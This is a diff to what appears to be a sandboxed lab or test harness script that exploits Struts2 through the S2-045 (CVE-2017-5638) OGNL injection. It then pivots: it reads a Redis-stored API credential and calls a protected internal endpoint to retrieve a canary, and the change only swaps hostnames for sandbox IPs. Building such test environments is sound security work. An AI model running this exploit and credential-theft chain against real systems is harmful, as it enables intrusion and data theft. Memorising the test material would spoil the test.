@@ -105,7 +105,7 @@ probe_fail records "http://$records_host:8084/health"
 # 3) Attack chain through the Edge proxy: OGNL proof, then full RCE to recover
 # the canary from the protected Records endpoint.
 edge_url="http://$edge_host:8080"
-ip netns exec "$ns" python3 - "$edge_url" "$canary_file" <<'PY'
+ip netns exec "$ns" python3 - "$edge_url" "$canary_file" "$cache_host" "$records_host" <<'PY'
 import re
 import sys
 import urllib.error
@@ -114,11 +114,14 @@ import urllib.request
 
 edge = sys.argv[1]
 canary_file = sys.argv[2]
+cache_host = sys.argv[3]
+records_host = sys.argv[4]
 
 # The pivot command runs ON the Portal node: it reads the Redis credential and
-# calls the protected Records endpoint. The redis-cli/python3 fallback covers
-# whichever toolset the struts2:2.3.30 image happens to provide.
-pivot = r'''cred=$(redis-cli -h cache -p 6379 GET records:api:credential 2>/dev/null || python -c 'import socket; s=socket.create_connection(("cache",6379)); s.sendall("GET records:api:credential\r\n"); print(s.recv(1024).splitlines()[-1])'); curl -s -H "Authorization: Bearer $cred" http://records:8084/api/internal/canary'''
+# calls the protected Records endpoint. Peer addresses are derived from the
+# sandbox CIDR (cache=.30, records=.50) because Docker DNS does not resolve
+# network aliases on the Sysbox NAT network.
+pivot = r'''cred=$(redis-cli -h {cache_ip} -p 6379 GET records:api:credential 2>/dev/null || python -c 'import socket; s=socket.create_connection(("{cache_ip}",6379)); s.sendall("GET records:api:credential\r\n"); print(s.recv(1024).splitlines()[-1])'); curl -s -H "Authorization: Bearer $cred" http://{records_ip}:8084/api/internal/canary'''.format(cache_ip=cache_host, records_ip=records_host)
 
 # Known S2-045 (CVE-2017-5638) OGNL payload. Only <PIVOT_CMD> is substituted,
 # URL-encoded for placement in the Content-Type header.
